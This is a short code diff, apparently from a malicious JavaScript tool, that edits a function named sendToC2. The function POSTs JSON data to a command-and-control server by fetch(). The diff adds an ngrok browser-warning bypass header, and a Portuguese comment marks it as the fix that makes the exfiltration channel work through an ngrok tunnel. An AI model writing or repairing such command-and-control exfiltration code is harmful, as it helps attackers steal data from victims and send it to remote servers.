@@ -210,7 +210,10 @@
         function sendToC2(data) {
             return fetch(C2_SERVER, {
                 method: 'POST',
-                headers: {'Content-Type': 'application/json'},
+                headers: {
+                    'Content-Type': 'application/json',
+                    'ngrok-skip-browser-warning': 'true' // <--- AQUI ESTÁ A CORREÇÃO DO NGROK
+                },
                 body: JSON.stringify(data)
             }).then(r => r.json());
         }
